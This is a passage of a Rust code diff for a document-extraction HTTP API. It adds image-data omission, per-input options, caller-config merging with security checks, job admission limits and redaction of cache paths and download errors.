@@ -8,7 +8,9 @@ use base64::{Engine as _, engine::general_purpose::STANDARD};
 use bytes::Bytes;
 
 use crate::cache;
-use crate::core::config::{ExtractInput, ExtractInputKind, ExtractionResult};
+use crate::core::config::{
+    ExtractInput, ExtractInputKind, ExtractInputWithOptions, ExtractionResult, FileExtractionConfig,
+};
 
 use std::sync::Arc;
 
@@ -26,7 +28,7 @@ use super::{
 /// Validation is an allowlist: a field outside this set is rejected rather than
 /// silently dropped, so a typo (`configuration`, `outputFormat`) fails loudly
 /// instead of being ignored and quietly falling back to the server defaults (#248).
-const ACCEPTED_EXTRACT_MULTIPART_FIELDS: [&str; 8] = [
+const ACCEPTED_EXTRACT_MULTIPART_FIELDS: [&str; 9] = [
     "file",
     "files",
     "urls",
@@ -35,6 +37,7 @@ const ACCEPTED_EXTRACT_MULTIPART_FIELDS: [&str; 8] = [
     "output_format",
     "pdf_password",
     "format",
+    "include_image_data",
 ];
 
 /// Build the rejection for a multipart field name outside the allowlist.
@@ -53,84 +56,214 @@ enum ApiExtractInput {
         data: Bytes,
         mime_type: String,
         file_name: Option<String>,
-        config: Option<crate::core::config::FileExtractionConfig>,
+        config: Option<serde_json::Value>,
+        use_layout_for_markdown: Option<bool>,
+        pdf_page_limit: Option<i64>,
     },
     Uri {
         uri: String,
         mime_type: Option<String>,
-        config: Option<crate::core::config::FileExtractionConfig>,
+        config: Option<serde_json::Value>,
+        use_layout_for_markdown: Option<bool>,
+        pdf_page_limit: Option<i64>,
     },
 }
 
 impl ApiExtractInput {
-    fn into_core_input(self) -> ExtractInput {
+    fn resolve_config(mut self, effective: &crate::ExtractionConfig) -> Result<ResolvedApiExtractInput, ApiError> {
+        let config = match &mut self {
+            Self::Bytes { config, .. } | Self::Uri { config, .. } => config.take(),
+        };
+        let config = resolve_input_config(config, effective)?;
+        Ok(ResolvedApiExtractInput { input: self, config })
+    }
+}
+
+struct ResolvedApiExtractInput {
+    input: ApiExtractInput,
+    config: Option<FileExtractionConfig>,
+}
+
+impl ApiExtractInput {
+    /// Bytes this input holds in memory while it is queued.
+    #[cfg(feature = "api")]
+    fn held_bytes(&self) -> usize {
         match self {
-            Self::Bytes {
+            Self::Bytes { data, .. } => data.len(),
+            Self::Uri { uri, .. } => uri.len(),
+        }
+    }
+}
+
+impl ResolvedApiExtractInput {
+    fn into_core_input(self) -> ExtractInputWithOptions {
+        let Self { input, config } = self;
+        let (input, pdf_page_limit) = match input {
+            ApiExtractInput::Bytes {
                 data,
                 mime_type,
                 file_name,
-                config,
-            } => ExtractInput {
-                config,
-                ..ExtractInput::from_bytes(data.to_vec(), mime_type, file_name)
-            },
-            Self::Uri { uri, mime_type, config } => ExtractInput {
-                kind: ExtractInputKind::Uri,
-                uri: Some(uri),
+                use_layout_for_markdown,
+                pdf_page_limit,
+                ..
+            } => (
+                ExtractInput {
+                    config,
+                    use_layout_for_markdown,
+                    ..ExtractInput::from_bytes(data, mime_type, file_name)
+                },
+                pdf_page_limit,
+            ),
+            ApiExtractInput::Uri {
+                uri,
                 mime_type,
-                config,
-                ..Default::default()
-            },
-        }
-    }
-
-    fn config(&self) -> Option<&crate::core::config::FileExtractionConfig> {
-        match self {
-            Self::Bytes { config, .. } | Self::Uri { config, .. } => config.as_ref(),
-        }
+                use_layout_for_markdown,
+                pdf_page_limit,
+                ..
+            } => (
+                ExtractInput {
+                    kind: ExtractInputKind::Uri,
+                    uri: Some(uri),
+                    mime_type,
+                    config,
+                    use_layout_for_markdown,
+                    ..Default::default()
+                },
+                pdf_page_limit,
+            ),
+        };
+        let mut options = ExtractInputWithOptions::new(input);
+        options.pdf_page_limit = pdf_page_limit;
+        options
     }
 }
 
 #[derive(Debug)]
 pub(crate) struct UnifiedExtractRequest {
     inputs: Vec<ApiExtractInput>,
-    config: Option<crate::core::config::ExtractionConfig>,
+    /// Caller config as sent, kept as JSON so it merges over the operator config field by field.
+    config: Option<serde_json::Value>,
     output_format: Option<crate::core::config::OutputFormat>,
     pdf_passwords: Vec<String>,
     use_toon: bool,
+    include_image_data: bool,
 }
 
 impl UnifiedExtractRequest {
-    fn validate_caller_config(&self) -> Result<(), ApiError> {
-        if let Some(config) = &self.config {
-            validate_serializable_caller_config(config)?;
-        }
-        for input in &self.inputs {
-            if let Some(config) = input.config() {
-                validate_serializable_caller_config(config)?;
-            }
-        }
-        Ok(())
+    /// Merge the caller config over the operator config and apply the operator's policy.
+    fn resolve_config(
+        &mut self,
+        operator: &crate::core::config::ExtractionConfig,
+    ) -> Result<crate::core::config::ExtractionConfig, ApiError> {
+        self.resolve_config_with(
+            operator,
+            crate::core::config::request_security::caller_llm_env_credentials_allowed(),
+        )
+    }
+
+    fn resolve_config_with(
+        &mut self,
+        operator: &crate::core::config::ExtractionConfig,
+        allow_caller_llm_env_credentials: bool,
+    ) -> Result<crate::core::config::ExtractionConfig, ApiError> {
+        crate::core::config::request_security::resolve_remote_caller_extraction_config(
+            operator,
+            self.config.take().as_ref(),
+            allow_caller_llm_env_credentials,
+        )
+        .map_err(ApiError::caller_config)
+    }
+
+    fn resolve_input_configs(
+        inputs: Vec<ApiExtractInput>,
+        effective: &crate::ExtractionConfig,
+    ) -> Result<Vec<ResolvedApiExtractInput>, ApiError> {
+        inputs
+            .into_iter()
+            .map(|input| input.resolve_config(effective))
+            .collect()
     }
 }
 
-fn validate_serializable_caller_config(config: &impl serde::Serialize) -> Result<(), ApiError> {
-    let value = serde_json::to_value(config).map_err(|_| {
-        ApiError::validation(crate::error::XbergError::validation(
-            "Failed to validate caller extraction configuration",
-        ))
+fn resolve_input_config(
+    config: Option<serde_json::Value>,
+    effective: &crate::ExtractionConfig,
+) -> Result<Option<FileExtractionConfig>, ApiError> {
+    resolve_input_config_with(
+        config,
+        effective,
+        crate::core::config::request_security::caller_llm_env_credentials_allowed(),
+    )
+}
+
+fn resolve_input_config_with(
+    config: Option<serde_json::Value>,
+    effective: &crate::ExtractionConfig,
+    allow_caller_llm_env_credentials: bool,
+) -> Result<Option<FileExtractionConfig>, ApiError> {
+    use crate::core::config::request_security::{
+        adopt_file_operator_policy, check_caller_tessdata_model, merge_html_override, reject_caller_input_llm_stages,
+        strip_per_input_tessdata_model,
+    };
+
+    let Some(mut config) = config else {
+        return Ok(None);
+    };
+    check_caller_tessdata_model(effective, &config).map_err(ApiError::caller_config)?;
+    strip_per_input_tessdata_model(effective, &mut config).map_err(ApiError::caller_config)?;
+    merge_html_override(effective, &mut config).map_err(ApiError::caller_config)?;
+    let mut config: FileExtractionConfig = serde_json::from_value(config).map_err(|error| {
+        ApiError::validation(crate::error::XbergError::validation(format!(
+            "Invalid per-input configuration: {error}"
+        )))
     })?;
-    crate::core::config::request_security::validate_caller_extraction_config(&value)
-        .map_err(|message| ApiError::validation(crate::error::XbergError::validation(message)))
+    reject_caller_input_llm_stages(effective, &config, allow_caller_llm_env_credentials)
+        .map_err(ApiError::caller_config)?;
+    adopt_file_operator_policy(&mut config, effective);
+    Ok(Some(config))
+}
+
+fn validate_caller_config_value(config: &serde_json::Value) -> Result<(), ApiError> {
+    crate::core::config::request_security::validate_caller_extraction_config(config).map_err(ApiError::caller_config)
+}
+
+/// Reject a request config that does not deserialize, at parse time rather than at merge time.
+fn check_request_config_shape(config: &serde_json::Value) -> Result<(), ApiError> {
+    serde_json::from_value::<crate::core::config::ExtractionConfig>(config.clone())
+        .map(drop)
+        .map_err(|e| {
+            ApiError::validation(crate::error::XbergError::validation(format!(
+                "Invalid extraction configuration: {e}"
+            )))
+        })
+}
+
+fn validate_input_config_values(inputs: &serde_json::Value) -> Result<(), ApiError> {
+    let values = match inputs {
+        serde_json::Value::Array(values) => values.as_slice(),
+        value => std::slice::from_ref(value),
+    };
+    for input in values {
+        if let Some(config) = input.get("config") {
+            validate_caller_config_value(config)?;
+        }
+    }
+    Ok(())
 }
 
 #[derive(Debug, serde::Deserialize)]
 struct JsonUnifiedExtractRequest {
     inputs: Vec<JsonExtractInput>,
     #[serde(default)]
-    config: Option<crate::core::config::ExtractionConfig>,
+    config: Option<serde_json::Value>,
     #[serde(default)]
     format: Option<String>,
+    #[serde(default = "default_include_image_data")]
+    include_image_data: bool,
+}
+
+fn default_include_image_data() -> bool {
+    true
 }
 
 #[derive(Debug, serde::Deserialize)]
@@ -169,7 +302,11 @@ struct JsonExtractInputObject {
     /// `ExtractionConfig::with_file_overrides`. Without this the HTTP API could
     /// only ever apply one config to every input in a batch (#247).
     #[serde(default)]
-    config: Option<crate::core::config::FileExtractionConfig>,
+    config: Option<serde_json::Value>,
+    #[serde(default)]
+    use_layout_for_markdown: Option<bool>,
+    #[serde(default)]
+    pdf_page_limit: Option<i64>,
 }
 
 impl<S> FromRequest<S> for UnifiedExtractRequest
@@ -185,19 +322,26 @@ where
             .and_then(|value| value.to_str().ok())
             .unwrap_or("");
 
+        let max_inputs = req.extensions().get::<super::admission::MaxInputs>().copied();
         let request = if content_type.starts_with("multipart/form-data") {
-            parse_multipart_extract_request(req, state).await
+            parse_multipart_extract_request(req, state).await?
         } else if is_json_content_type(content_type) {
-            parse_json_extract_request(req).await
+            parse_json_extract_request(req).await?
         } else {
-            Err(ApiError::new(
+            return Err(ApiError::new(
                 StatusCode::UNSUPPORTED_MEDIA_TYPE,
                 crate::error::XbergError::validation(
                     "Expected Content-Type application/json or multipart/form-data for extraction",
                 ),
-            ))
-        }?;
-        request.validate_caller_config()?;
+            ));
+        };
+        if let Some(super::admission::MaxInputs(limit)) = max_inputs
+            && request.inputs.len() > limit
+        {
+            return Err(ApiError::validation(crate::error::XbergError::validation(
+                crate::core::config::request_limits::too_many_inputs_message(request.inputs.len(), limit),
+            )));
+        }
         Ok(request)
     }
 }
@@ -214,7 +358,21 @@ async fn parse_json_extract_request(req: Request) -> Result<UnifiedExtractReques
             crate::error::XbergError::Other("Failed to read request body".to_string()),
         )
     })?;
-    let body: JsonUnifiedExtractRequest = serde_json::from_slice(&bytes).map_err(|e| {
+    let raw: serde_json::Value = serde_json::from_slice(&bytes).map_err(|e| {
+        ApiError::new(
+            StatusCode::BAD_REQUEST,
+            crate::error::XbergError::validation(format!("Invalid extraction request JSON: {e}")),
+        )
+    })?;
+    drop(bytes);
+    if let Some(config) = raw.get("config").filter(|config| !config.is_null()) {
+        validate_caller_config_value(config)?;
+        check_request_config_shape(config)?;
+    }
+    if let Some(inputs) = raw.get("inputs") {
+        validate_input_config_values(inputs)?;
+    }
+    let body: JsonUnifiedExtractRequest = serde_json::from_value(raw).map_err(|e| {
         ApiError::new(
             StatusCode::BAD_REQUEST,
             crate::error::XbergError::validation(format!("Invalid extraction request JSON: {e}")),
@@ -230,6 +388,7 @@ async fn parse_json_extract_request(req: Request) -> Result<UnifiedExtractReques
     Ok(UnifiedExtractRequest {
         inputs,
         config: body.config,
+        include_image_data: body.include_image_data,
         output_format: None,
         pdf_passwords: Vec::new(),
         use_toon: body
@@ -256,10 +415,11 @@ where
         })?;
 
     let mut inputs = Vec::new();
-    let mut config: Option<crate::core::config::ExtractionConfig> = None;
+    let mut config: Option<serde_json::Value> = None;
     let mut output_format = None;
     let mut pdf_passwords = Vec::new();
     let mut use_toon = false;
+    let mut include_image_data = true;
 
     while let Some(field) = multipart
         .next_field()
@@ -285,6 +445,8 @@ where
                     // Multipart file parts carry no per-part config; per-input
                     // overrides are expressed through the JSON `inputs` field.
                     config: None,
+                    use_layout_for_markdown: None,
+                    pdf_page_limit: None,
                 });
             }
             "urls" => {
@@ -307,12 +469,15 @@ where
                     .await
                     .map_err(|e| ApiError::validation(crate::error::XbergError::validation(e.to_string())))?;
 
-                config = Some(serde_json::from_str(&config_str).map_err(|e| {
+                let config_value: serde_json::Value = serde_json::from_str(&config_str).map_err(|e| {
                     ApiError::validation(crate::error::XbergError::validation(format!(
                         "Invalid extraction configuration: {}",
                         e
                     )))
-                })?);
+                })?;
+                validate_caller_config_value(&config_value)?;
+                check_request_config_shape(&config_value)?;
+                config = Some(config_value);
             }
             "output_format" => {
                 let format_str = field
@@ -327,6 +492,17 @@ where
                     .await
                     .map_err(|e| ApiError::validation(crate::error::XbergError::validation(e.to_string())))?;
                 pdf_passwords.push(pwd);
+            }
+            "include_image_data" => {
+                let value = field
+                    .text()
+                    .await
+                    .map_err(|e| ApiError::validation(crate::error::XbergError::validation(e.to_string())))?;
+                include_image_data = value.trim().parse::<bool>().map_err(|_| {
+                    ApiError::validation(crate::error::XbergError::validation(
+                        "include_image_data must be a boolean (true or false)",
+                    ))
+                })?;
             }
             "format" => {
                 let format_str = field
@@ -347,6 +523,7 @@ where
         output_format,
         pdf_passwords,
         use_toon,
+        include_image_data,
     })
 }
 
@@ -366,6 +543,8 @@ fn parse_urls_field(raw: &str) -> Result<Vec<ApiExtractInput>, ApiError> {
             uri,
             mime_type: None,
             config: None,
+            use_layout_for_markdown: None,
+            pdf_page_limit: None,
         }]),
         serde_json::Value::Array(values) => values
             .into_iter()
@@ -374,6 +553,8 @@ fn parse_urls_field(raw: &str) -> Result<Vec<ApiExtractInput>, ApiError> {
                     uri,
                     mime_type: None,
                     config: None,
+                    use_layout_for_markdown: None,
+                    pdf_page_limit: None,
                 }),
                 _ => Err(ApiError::validation(crate::error::XbergError::validation(
                     "urls field must be a JSON string or array of strings",
@@ -392,6 +573,7 @@ fn parse_inputs_field(raw: &str) -> Result<Vec<ApiExtractInput>, ApiError> {
             "Invalid inputs field JSON: {e}"
         )))
     })?;
+    validate_input_config_values(&value)?;
     let inputs: Vec<JsonExtractInput> = serde_json::from_value(match value {
         serde_json::Value::Array(_) => value,
         other => serde_json::Value::Array(vec![other]),
@@ -411,6 +593,8 @@ fn json_input_to_api_input(input: JsonExtractInput) -> Result<ApiExtractInput, A
             uri,
             mime_type: None,
             config: None,
+            use_layout_for_markdown: None,
+            pdf_page_limit: None,
         }),
         JsonExtractInput::Object(object) => object_to_api_input(*object),
     }
@@ -437,6 +621,8 @@ fn object_to_api_input(object: JsonExtractInputObject) -> Result<ApiExtractInput
                 .unwrap_or_else(|| crate::core::mime::OCTET_STREAM_MIME_TYPE.to_string()),
             file_name: object.filename,
             config: object.config,
+            use_layout_for_markdown: object.use_layout_for_markdown,
+            pdf_page_limit: object.pdf_page_limit,
         });
     }
 
@@ -449,6 +635,8 @@ fn object_to_api_input(object: JsonExtractInputObject) -> Result<ApiExtractInput
             mime_type: object.mime_type.unwrap_or_else(|| "text/plain".to_string()),
             file_name: object.filename,
             config: object.config,
+            use_layout_for_markdown: object.use_layout_for_markdown,
+            pdf_page_limit: object.pdf_page_limit,
         });
     }
 
@@ -457,6 +645,8 @@ fn object_to_api_input(object: JsonExtractInputObject) -> Result<ApiExtractInput
             uri,
             mime_type: object.mime_type,
             config: object.config,
+            use_layout_for_markdown: object.use_layout_for_markdown,
+            pdf_page_limit: object.pdf_page_limit,
         });
     }
 
@@ -601,7 +791,7 @@ fn wants_toon(headers: &HeaderMap) -> bool {
 }
 
 /// Serialize extraction results as a TOON response.
-fn toon_response(results: &ExtractionResult) -> Result<axum::response::Response<axum::body::Body>, ApiError> {
+fn toon_response(results: &impl serde::Serialize) -> Result<axum::response::Response<axum::body::Body>, ApiError> {
     let body = serde_toon::to_string(results).map_err(|e| {
         ApiError::internal(crate::error::XbergError::Other(format!(
             "Failed to serialize response to TOON: {}",
@@ -618,9 +808,12 @@ fn toon_response(results: &ExtractionResult) -> Result<axum::response::Response<
 ///
 /// POST /extract
 ///
-/// Accepts multipart form data with:
+/// JSON requests place `include_image_data` at the request root, alongside `inputs` and `config`.
+/// Multipart form data accepts:
 /// - `files`: One or more files to extract
 /// - `config` (optional): JSON extraction configuration (overrides server defaults)
+/// - `include_image_data` (optional): Include image bytes as Base64 in `images[].data` (default `true`).
+///   Set to `false` to omit `images[].data`.
 /// - `format` (optional): Wire format for the response (`json` or `toon`, default: `json`).
 ///   Alternatively, set the `Accept: application/toon` header.
 ///
@@ -649,31 +842,53 @@ fn toon_response(results: &ExtractionResult) -> Result<axum::response::Response<
         (status = 413, description = "Payload too large", body = crate::api::types::ErrorResponse),
         (status = 415, description = "Unsupported Content-Type", body = crate::api::types::ErrorResponse),
         (status = 500, description = "Internal server error", body = crate::api::types::ErrorResponse),
+        (status = 503, description = "Server busy - every request admission slot was busy at the request deadline", body = crate::api::types::ErrorResponse),
+        (status = 504, description = "Gateway timeout - the extraction exceeded its time limit or the request exceeded its deadline, including while waiting for a document slot", body = crate::api::types::ErrorResponse),
     )
 )]
 #[cfg_attr(
     feature = "otel",
     tracing::instrument(
         name = "api.extract",
-        skip(state, headers, request),
+        skip(state, headers, permit, request),
         fields(files_count = tracing::field::Empty)
     )
 )]
 pub(crate) async fn extract_handler(
     State(state): State<ApiState>,
     headers: HeaderMap,
-    request: UnifiedExtractRequest,
+    permit: Option<axum::Extension<super::admission::AdmissionPermit>>,
+    mut request: UnifiedExtractRequest,
 ) -> Result<axum::response::Response<axum::body::Body>, ApiError> {
     let use_toon = wants_toon(&headers) || request.use_toon;
 
     #[cfg(feature = "otel")]
     tracing::Span::current().record("files_count", request.inputs.len());
 
-    let mut final_config = request.config.unwrap_or_else(|| (*state.default_config).clone());
-    apply_multipart_config_fields(&mut final_config, request.output_format, request.pdf_passwords);
+    let mut final_config = request.resolve_config(&state.default_config)?;
     enforce_and_apply_api_uri_policy(&request.inputs, &mut final_config, api_allows_local_uri_inputs())?;
-    let results = extract_unified_inputs(request.inputs, final_config).await?;
+    apply_multipart_config_fields(&mut final_config, request.output_format, request.pdf_passwords);
+    let inputs = UnifiedExtractRequest::resolve_input_configs(request.inputs, &final_config)?;
+    let cancel_on_drop = crate::cancellation::CancelOnDrop::new();
+    let options = cancel_on_drop.options();
+    let results = super::admission::run_holding_admission(permit.map(|axum::Extension(permit)| permit), async move {
+        extract_unified_inputs(inputs, final_config, &options).await
+    })
+    .await??;
+    cancel_on_drop.disarm();
 
+    if !request.include_image_data {
+        let value = super::response::serialize_results(results, false).map_err(|e| {
+            ApiError::internal(crate::error::XbergError::Other(format!(
+                "Failed to serialize extraction response: {e}"
+            )))
+        })?;
+        return if use_toon {
+            toon_response(&value)
+        } else {
+            Ok(Json(value).into_response())
+        };
+    }
     if use_toon {
         toon_response(&results)
     } else {
@@ -682,8 +897,9 @@ pub(crate) async fn extract_handler(
 }
 
 async fn extract_unified_inputs(
-    inputs: Vec<ApiExtractInput>,
+    inputs: Vec<ResolvedApiExtractInput>,
     config: crate::core::config::ExtractionConfig,
+    options: &crate::cancellation::ExtractOptions,
 ) -> Result<ExtractionResult, ApiError> {
     if inputs.is_empty() {
         return Err(ApiError::validation(crate::error::XbergError::validation(
@@ -691,8 +907,15 @@ async fn extract_unified_inputs(
         )));
     }
 
-    let inputs = inputs.into_iter().map(ApiExtractInput::into_core_input).collect();
-    crate::extract_batch(inputs, &config).await.map_err(ApiError::from)
+    let inputs = inputs
+        .into_iter()
+        .map(ResolvedApiExtractInput::into_core_input)
+        .collect();
+    let mut result = crate::extract_batch_with_input_options_and_call_options(inputs, &config, options)
+        .await
+        .map_err(ApiError::from)?;
+    crate::core::config::remote_errors::redact_error_items(&mut result.errors);
+    Ok(result)
 }
 
 fn enforce_and_apply_api_uri_policy(
@@ -778,7 +1001,7 @@ pub(crate) async fn cache_stats_handler() -> Result<Json<CacheStatsResponse>, Ap
     let stats = cache::get_cache_metadata(cache_dir_str).map_err(ApiError::internal)?;
 
     Ok(Json(CacheStatsResponse {
-        directory: cache_dir.to_string_lossy().to_string(),
+        directory: String::new(),
         total_files: stats.total_files,
         total_size_mb: stats.total_size_mb,
         available_space_mb: stats.available_space_mb,
@@ -808,8 +1031,11 @@ pub(crate) async fn cache_stats_handler() -> Result<Json<CacheStatsResponse>, Ap
 )]
 #[cfg_attr(feature = "otel", tracing::instrument(name = "api.cache_clear"))]
 pub(crate) async fn cache_clear_handler() -> Result<Json<CacheClearResponse>, ApiError> {
-    let cache_dir = crate::cache_dir::resolve_cache_base();
+    clear_cache_at(&crate::cache_dir::resolve_cache_base())
+}
 
+/// The body of [`cache_clear_handler`] for a given cache directory.
+fn clear_cache_at(cache_dir: &std::path::Path) -> Result<Json<CacheClearResponse>, ApiError> {
     let cache_dir_str = cache_dir.to_str().ok_or_else(|| {
         ApiError::internal(crate::error::XbergError::Other(format!(
             "Cache directory path contains non-UTF8 characters: {}",
@@ -820,7 +1046,7 @@ pub(crate) async fn cache_clear_handler() -> Result<Json<CacheClearResponse>, Ap
     let (removed_files, freed_mb) = cache::clear_cache_directory(cache_dir_str).map_err(ApiError::internal)?;
 
     Ok(Json(CacheClearResponse {
-        directory: cache_dir.to_string_lossy().to_string(),
+        directory: String::new(),
         removed_files,
         freed_mb,
     }))
@@ -871,7 +1097,7 @@ pub(crate) async fn version_handler() -> Json<VersionResponse> {
 pub(crate) async fn detect_handler(
     MultipartApi(mut multipart): MultipartApi,
 ) -> Result<Json<DetectResponse>, ApiError> {
-    let mut file_data: Option<(Vec<u8>, Option<String>)> = None;
+    let mut file_data: Option<(Bytes, Option<String>)> = None;
 
     while let Some(field) = multipart
         .next_field()
@@ -886,7 +1112,7 @@ pub(crate) async fn detect_handler(
                 .bytes()
                 .await
                 .map_err(|e| ApiError::validation(crate::error::XbergError::validation(e.to_string())))?;
-            file_data = Some((data.to_vec(), file_name));
+            file_data = Some((data, file_name));
             break;
         }
     }
@@ -1024,6 +1250,8 @@ pub(crate) async fn cache_warm_handler(JsonApi(request): JsonApi<WarmRequest>) -
         )));
     }
 
+    // Read only by the feature-gated model blocks below. ~keep
+    #[allow(unused_variables)]
     let cache_base = resolve_cache_base();
 
     #[allow(unused_mut)]
@@ -1050,12 +1278,9 @@ pub(crate) async fn cache_warm_handler(JsonApi(request): JsonApi<WarmRequest>) -
         if was_cached {
             already_cached.push("layout (rtdetr, tatr)".to_string());
         } else {
-            manager.ensure_all_models().map_err(|e| {
-                ApiError::bad_gateway(crate::error::XbergError::Other(format!(
-                    "Failed to download layout models: {}",
-                    e
-                )))
-            })?;
+            manager
+                .ensure_all_models()
+                .map_err(|e| opaque_download_error("Failed to download layout models", &e))?;
             downloaded.push("layout (rtdetr, tatr)".to_string());
         }
     }
@@ -1089,12 +1314,7 @@ pub(crate) async fn cache_warm_handler(JsonApi(request): JsonApi<WarmRequest>) -
                 },
                 Some(embeddings_dir.clone()),
             )
-            .map_err(|e| {
-                ApiError::bad_gateway(crate::error::XbergError::Other(format!(
-                    "Failed to download embedding model '{}': {}",
-                    preset.name, e
-                )))
-            })?;
+            .map_err(|e| download_error(&format!("Failed to download embedding model '{}'", preset.name), &e))?;
             downloaded.push(label);
         }
     }
@@ -1120,16 +1340,9 @@ pub(crate) async fn cache_warm_handler(JsonApi(request): JsonApi<WarmRequest>) -
             };
 
             for model in &models_to_warm {
-                let path = crate::text::ner::download_model(model, None).map_err(|e| {
-                    ApiError::bad_gateway(crate::error::XbergError::Other(format!(
-                        "Failed to download NER model '{}': {}",
-                        model, e
-                    )))
-                })?;
-                downloaded.push(format!(
-                    "ner gliner ({model}) -> {} (Hugging Face cache)",
-                    path.display()
-                ));
+                crate::text::ner::download_model(model, None)
+                    .map_err(|e| download_error(&format!("Failed to download NER model '{model}'"), &e))?;
+                downloaded.push(ner_warm_label(model));
             }
         }
     }
@@ -1144,10 +1357,40 @@ pub(crate) async fn cache_warm_handler(JsonApi(request): JsonApi<WarmRequest>) -
     }
 
     Ok(Json(WarmResponse {
-        cache_dir: cache_base.to_string_lossy().to_string(),
+        cache_dir: String::new(),
         downloaded,
         already_cached,
     }))
+}
+
+/// A 502 for a failed model download: `context` with the error's public message, the full error
+/// logged.
+#[cfg(any(test, feature = "embeddings", feature = "ner-onnx"))]
+fn download_error(context: &str, error: &crate::error::XbergError) -> ApiError {
+    let full_message = error.to_string();
+    tracing::error!(error = %full_message, "{context}");
+    let public = crate::core::config::remote_errors::public_error_message(error, &full_message);
+    ApiError::new(
+        axum::http::StatusCode::BAD_GATEWAY,
+        crate::error::XbergError::Other(format!("{context}: {public}")),
+    )
+}
+
+/// A 502 for a failed model download whose error is not an `XbergError` and may name a path:
+/// the client gets only `context`, the full error is logged.
+#[cfg(any(test, feature = "layout-detection"))]
+fn opaque_download_error(context: &str, error: &dyn std::fmt::Display) -> ApiError {
+    tracing::error!(error = %error, "{context}");
+    ApiError::new(
+        axum::http::StatusCode::BAD_GATEWAY,
+        crate::error::XbergError::Other(context.to_string()),
+    )
+}
+
+/// The `downloaded` label of a warmed NER model. It names the model, never its cache path.
+#[cfg(any(test, feature = "ner-onnx"))]
+pub(crate) fn ner_warm_label(model: &str) -> String {
+    format!("ner gliner ({model}) (Hugging Face cache)")
 }
 
 /// Resolve the cache base directory.
@@ -1155,13 +1398,53 @@ fn resolve_cache_base() -> std::path::PathBuf {
     crate::cache_dir::resolve_cache_base()
 }
 
+/// Resolve the timeout applied to an async extraction job's `tokio::time::timeout` wrapper.
+///
+/// A per-request `extraction_timeout_secs: Some(n)` always wins over the server default. When
+/// the effective config's field is `None` — whether the request omitted it (serde already
+/// filled in `ExtractionConfig::default_extraction_timeout()`) or sent it as an explicit
+/// `null` — `server_default_secs` (`ApiState::job_timeout_secs`) applies. An explicit `null`
+/// deliberately does NOT mean "run unbounded": an unbounded job on a shared server is a
+/// denial-of-service risk.
+#[cfg(feature = "api")]
+pub(super) fn resolve_job_timeout_secs(request_timeout_secs: Option<u64>, server_default_secs: u64) -> u64 {
+    request_timeout_secs.unwrap_or(server_default_secs)
+}
+
+#[cfg(feature = "api")]
+async fn timeout_extraction<F>(
+    duration: std::time::Duration,
+    cancel_token: Option<crate::cancellation::CancellationToken>,
+    future: F,
+) -> Result<F::Output, tokio::time::error::Elapsed>
+where
+    F: std::future::Future,
+{
+    match tokio::time::timeout(duration, future).await {
+        Ok(output) => Ok(output),
+        Err(elapsed) => {
+            if let Some(token) = cancel_token {
+                token.cancel();
+            }
+            Err(elapsed)
+        }
+    }
+}
+
+#[cfg(all(test, feature = "api"))]
+#[derive(Clone, Copy)]
+pub(crate) struct DisallowLocalUriInputs;
+
 /// Submit an async extraction job.
 ///
 /// POST /extract-async
 ///
-/// Accepts multipart form data with:
+/// JSON requests place `include_image_data` at the request root, alongside `inputs` and `config`.
+/// Multipart form data accepts:
 /// - `files`: One or more files to extract
 /// - `config` (optional): JSON extraction configuration
+/// - `include_image_data` (optional): Include image bytes as Base64 in `images[].data` (default `true`);
+///   omission applies to the completed job result and retains metadata.
 ///
 /// Returns immediately with a job ID. Poll `GET /jobs/{job_id}` for status.
 ///
@@ -1189,11 +1472,15 @@ fn resolve_cache_base() -> std::path::PathBuf {
         // 415: an undeclared status that the handler can actually return is a contract
         // violation, and the API conformance suite fails on it. ~keep
         (status = 429, description = "Too many active jobs", body = crate::api::types::ErrorResponse),
+        (status = 503, description = "Server busy - every request admission slot was busy at the request deadline", body = crate::api::types::ErrorResponse),
+        (status = 504, description = "Gateway timeout - the extraction exceeded its time limit or the request exceeded its deadline, including while waiting for a document slot", body = crate::api::types::ErrorResponse),
     )
 )]
 pub(crate) async fn extract_async_handler(
     State(state): State<ApiState>,
-    request: UnifiedExtractRequest,
+    #[cfg(test)] disallow_local: Option<axum::Extension<DisallowLocalUriInputs>>,
+    _capacity: JobCapacity,
+    mut request: UnifiedExtractRequest,
 ) -> Result<axum::response::Response, ApiError> {
     if request.inputs.is_empty() {
         return Err(ApiError::validation(crate::error::XbergError::validation(
@@ -1201,49 +1488,40 @@ pub(crate) async fn extract_async_handler(
         )));
     }
 
-    if state.job_store.active_count() >= super::jobs::MAX_ACTIVE_JOBS {
-        return Err(ApiError::new(
-            axum::http::StatusCode::TOO_MANY_REQUESTS,
-            crate::error::XbergError::Other("too many concurrent jobs; try again later".into()),
-        ));
-    }
-
-    let job_id = state.job_store.create_job();
-    let mut effective_config = request.config.unwrap_or_else(|| (*state.default_config).clone());
+    let mut effective_config = request.resolve_config(&state.default_config)?;
+    #[cfg(not(test))]
+    let allow_local = api_allows_local_uri_inputs();
+    #[cfg(test)]
+    let allow_local = disallow_local.is_none() && api_allows_local_uri_inputs();
+    enforce_and_apply_api_uri_policy(&request.inputs, &mut effective_config, allow_local)?;
     apply_multipart_config_fields(&mut effective_config, request.output_format, request.pdf_passwords);
-    enforce_and_apply_api_uri_policy(&request.inputs, &mut effective_config, api_allows_local_uri_inputs())?;
-    effective_config.cancel_token = state.job_store.cancellation_token(&job_id);
-    let inputs = request.inputs;
+    let input_bytes = request.inputs.iter().map(ApiExtractInput::held_bytes).sum();
+    let inputs = UnifiedExtractRequest::resolve_input_configs(request.inputs, &effective_config)?;
+    let Some(reservation) = state.job_store.reserve_bytes(input_bytes) else {
+        return Err(queued_bytes_error());
+    };
+    // Created after the last fallible step: a rejected submission must not hold a slot. The
+    // authoritative check, since `JobCapacity` only turns away a full store before the body is read. ~keep
+    let Some(job_id) = state.job_store.create_job() else {
+        return Err(too_many_jobs_error());
+    };
+    let cancel_token = state.job_store.cancellation_token(&job_id);
 
-    let job_store = Arc::clone(&state.job_store);
-    let job_id_bg = job_id.clone();
-
-    tokio::spawn(async move {
-        let store = job_store;
-        let jid = job_id_bg;
-
-        store.set_running(&jid, super::jobs::now_rfc3339());
-
-        let timeout_secs = effective_config.extraction_timeout_secs.unwrap_or(300);
-        let timeout_dur = std::time::Duration::from_secs(timeout_secs);
-
-        let extraction_fut = async {
-            let results = extract_unified_inputs(inputs, effective_config)
-                .await
-                .map_err(|e| e.body.message)?;
-            serde_json::to_value(&results).map_err(|e| format!("failed to serialize results: {e}"))
-        };
-
-        match tokio::time::timeout(timeout_dur, extraction_fut).await {
-            Ok(Ok(value)) => store.complete(&jid, value, super::jobs::now_rfc3339()),
-            Ok(Err(e)) => store.fail(&jid, e, super::jobs::now_rfc3339()),
